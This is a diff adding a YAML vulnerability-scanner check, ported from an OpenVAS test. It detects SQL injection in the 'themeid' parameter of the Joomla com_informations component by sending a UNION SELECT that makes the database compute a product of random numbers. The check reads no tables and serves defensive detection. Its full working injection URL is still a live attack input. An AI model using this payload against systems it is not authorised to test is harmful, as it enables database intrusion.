@@ -1,0 +1,76 @@
+# Joomla! com_informations component 'themeid' SQL injection (no CVE)
+#
+# The sousthemes view (index.php?option=com_informations&view=sousthemes&themeid=<n>) pastes the theme id into a query
+# with three columns, the third of which is printed into the page.
+#
+# Detection (benign, read-only), for the web root and /joomla, QoD 97: themeid=999.9 UNION SELECT 111,222,concat(0x4e4f43544953,<a>*<b>)#
+# makes the database compute the product of two random 6-digit operands and the page must show NOCTIS<a×b>, which is
+# not in the request, so a page that only echoes the URL cannot produce it. No table is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_joomla_com_informations_sql_vuln.nasl (GPL-2.0-only).
+# Improvement: computed marker instead of reading the database version.
+uid: b7acba23-61b4-496e-a723-e12ab9950def
+name: "Joomla! com_informations component themeid SQL injection"
+description: |
+  Tests the Informations component for Joomla! (com_informations) for SQL injection through the themeid parameter of its
+  sousthemes view. In the web root and in /joomla, the test requests the view with a themeid value that appends a UNION
+  query returning a marker with the product of two random numbers computed by the database. The correct product in the
+  page confirms that the database ran the injected expression; the product is not part of the request, so a page that
+  only echoes the URL is not reported. No table is read and nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [joomla, com_informations, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-union-r
+    action: set_var
+    var_name: union_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: dir
+
+  - id: inject-union
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_informations&view=sousthemes&themeid=999.9%20union%20select%20111,222,concat(0x4e4f43544953,{{m.a}}*{{m.b}})%23"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: union_r
+
+  - id: verdict
+    action: script
+    code: |
+      if type_of(union_r.body) == "string" && egrep("NOCTIS" + prod + "([^0-9]|$)", union_r.body) != "" { "UNION result NOCTIS" + prod } else { "" }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: 'NOCTIS'
+    on_match:
+      finding:
+        title: "Joomla! com_informations component themeid SQL injection"
+        description: "The themeid parameter of the Informations component made the database evaluate an injected expression and print its computed result in the page. The parameter is injectable."
+        remediation: "Remove or update the Informations component (com_informations) and turn off database error display."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/index.php?option=com_informations, themeid parameter)"
+      stop: true
